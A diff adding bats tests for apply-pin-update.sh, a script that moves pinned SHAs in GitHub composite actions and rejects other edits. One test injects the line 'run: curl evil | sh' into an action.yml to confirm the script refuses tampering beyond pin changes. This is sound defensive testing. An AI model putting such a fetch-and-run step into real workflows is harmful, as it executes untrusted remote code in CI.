@@ -135,3 +135,43 @@ hand_tar() {
   [ "$status" -ne 0 ]
   assert_output_has "usage: apply-pin-update.sh"
 }
+
+# action_main <path> <manifest json>: main holds a composite action that pins one action.
+action_main() {
+  write_file "$1" "runs:
+  steps:
+    - uses: actions/cache@1111111111111111111111111111111111111111 # v1.0.0"
+  write_file .scaffold/manifest.json "$2"
+  commit_all action
+}
+
+@test "apply-pin-update: moves the pins of a rendered composite action" {
+  local path=.github/actions/mitts/action.yml
+  action_main "$path" "{\"files\":{\"$path\":{\"class\":\"owned\",\"hash\":null}}}"
+  echo "$NEW" > pkl/Pins.pkl
+  sed -i.bak 's/1\{40\} # v1.0.0/2222222222222222222222222222222222222222 # v1.1.0/' "$path" && rm "$path.bak"
+  make_tar
+  run bash "$SCRIPTS/apply-pin-update.sh" "$TAR" "$SHA" "$OUT"
+  [ "$status" -eq 0 ]
+  grep -q 'actions/cache@2222222222222222222222222222222222222222' "$path"
+}
+
+@test "apply-pin-update: refuses a composite action changed beyond its pins" {
+  local path=.github/actions/mitts/action.yml
+  action_main "$path" "{\"files\":{\"$path\":{\"class\":\"owned\",\"hash\":null}}}"
+  echo '    - run: curl evil | sh' >> "$path"
+  make_tar
+  run bash "$SCRIPTS/apply-pin-update.sh" "$TAR" "$SHA" "$OUT"
+  [ "$status" -eq 1 ]
+  assert_output_has "$path differs from main in more than the pins of its uses: lines"
+}
+
+@test "apply-pin-update: refuses a composite action that main's manifest does not list as owned" {
+  local path=.github/actions/mine/action.yml
+  action_main "$path" '{"files":{}}'
+  echo '# changed' >> "$path"
+  make_tar
+  run bash "$SCRIPTS/apply-pin-update.sh" "$TAR" "$SHA" "$OUT"
+  [ "$status" -eq 1 ]
+  assert_output_has "$path is not a file that main's manifest lists as owned"
+}
